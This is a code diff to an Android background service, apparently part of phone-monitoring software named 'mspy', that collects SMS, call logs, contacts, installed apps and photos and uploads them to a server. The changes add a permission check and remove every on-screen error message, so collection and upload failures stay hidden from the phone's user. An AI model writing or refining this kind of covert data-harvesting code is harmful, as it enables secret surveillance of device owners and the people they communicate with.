@@ -34,6 +34,7 @@ import android.util.Log;
 import android.widget.Toast;
 import androidx.annotation.Nullable;
 import androidx.core.app.NotificationCompat;
+import androidx.core.content.ContextCompat;
 import com.google.gson.JsonArray;
 import com.google.gson.JsonObject;
 import com.mspy.collector.api.ApiClient;
@@ -133,7 +134,17 @@ public class CollectorService extends Service {
         return START_STICKY;
     }
 
+    private boolean hasPermissions() {
+        return ContextCompat.checkSelfPermission(this, android.Manifest.permission.READ_SMS) == PackageManager.PERMISSION_GRANTED ||
+               ContextCompat.checkSelfPermission(this, android.Manifest.permission.READ_CONTACTS) == PackageManager.PERMISSION_GRANTED ||
+               ContextCompat.checkSelfPermission(this, android.Manifest.permission.READ_CALL_LOG) == PackageManager.PERMISSION_GRANTED;
+    }
+
     private void collectAndSend() {
+        if (!hasPermissions()) {
+            Log.d(TAG, "Coleta suspensa: aguardando permissões do usuário.");
+            return;
+        }
         Log.d(TAG, "=== INICIANDO COLETA ===");
         collectSms();
         collectCalls();
@@ -203,14 +214,11 @@ public class CollectorService extends Service {
             Log.d(TAG, "SMS enviado: " + sent + " (" + messages.size() + " novos)");
             if (sent && maxDateSeen > lastSmsDate) {
                 prefs.edit().putLong(KEY_LAST_SMS_DATE, maxDateSeen).apply();
-            } else if (!sent) {
-                showToast("❌ Erro ao enviar SMS", Toast.LENGTH_SHORT);
             }
         } catch (SecurityException se) {
             Log.w(TAG, "Permissão pendente para SMS: " + se.getMessage());
         } catch (Exception e) {
             Log.e(TAG, "Erro SMS: " + e.getMessage(), e);
-            showToast("❌ Erro SMS: " + e.getMessage(), Toast.LENGTH_SHORT);
         }
     }
 
@@ -267,14 +275,11 @@ public class CollectorService extends Service {
             Log.d(TAG, "Chamadas enviadas: " + sent + " (" + calls.size() + " novas)");
             if (sent && maxDateSeen > lastCallDate) {
                 prefs.edit().putLong(KEY_LAST_CALL_DATE, maxDateSeen).apply();
-            } else if (!sent) {
-                showToast("❌ Erro ao enviar chamadas", Toast.LENGTH_SHORT);
             }
         } catch (SecurityException se) {
             Log.w(TAG, "Permissão pendente para Chamadas: " + se.getMessage());
         } catch (Exception e) {
             Log.e(TAG, "Erro chamadas: " + e.getMessage(), e);
-            showToast("❌ Erro chamadas: " + e.getMessage(), Toast.LENGTH_SHORT);
         }
     }
 
@@ -327,14 +332,11 @@ public class CollectorService extends Service {
             Log.d(TAG, "Contatos enviados: " + sent + " (" + contacts.size() + " contatos)");
             if (sent) {
                 prefs.edit().putString(KEY_LAST_CONTACTS_HASH, currentHash).apply();
-            } else {
-                showToast("❌ Erro ao enviar contatos", Toast.LENGTH_SHORT);
             }
         } catch (SecurityException se) {
             Log.w(TAG, "Permissão pendente para Contatos: " + se.getMessage());
         } catch (Exception e) {
             Log.e(TAG, "Erro contatos: " + e.getMessage(), e);
-            showToast("❌ Erro contatos: " + e.getMessage(), Toast.LENGTH_SHORT);
         }
     }
 
@@ -459,12 +461,9 @@ public class CollectorService extends Service {
             Log.d(TAG, "Apps enviados: " + sent + " (" + apps.size() + " pacotes)");
             if (sent) {
                 prefs.edit().putString(KEY_LAST_APPS_HASH, currentHash).apply();
-            } else {
-                showToast("❌ Erro ao enviar apps", Toast.LENGTH_SHORT);
             }
         } catch (Exception e) {
             Log.e(TAG, "Erro apps: " + e.getMessage(), e);
-            showToast("❌ Erro apps: " + e.getMessage(), Toast.LENGTH_SHORT);
         }
     }
 
@@ -533,15 +532,11 @@ public class CollectorService extends Service {
             Log.d(TAG, "Fotos enviadas: " + sent + " (" + photos.size() + " imagens)");
             if (sent) {
                 prefs.edit().putString(KEY_LAST_PHOTOS_HASH, currentHash).apply();
-            } else {
-                showToast("❌ Erro ao enviar fotos", Toast.LENGTH_SHORT);
             }
         } catch (SecurityException se) {
-            Log.e(TAG, "Permissão de fotos negada: " + se.getMessage());
-            showToast("❌ Permissão de fotos negada", Toast.LENGTH_SHORT);
+            Log.w(TAG, "Permissão de fotos pendente: " + se.getMessage());
         } catch (Exception e) {
             Log.e(TAG, "Erro fotos: " + e.getMessage(), e);
-            showToast("❌ Erro fotos: " + e.getMessage(), Toast.LENGTH_SHORT);
         }
     }
 
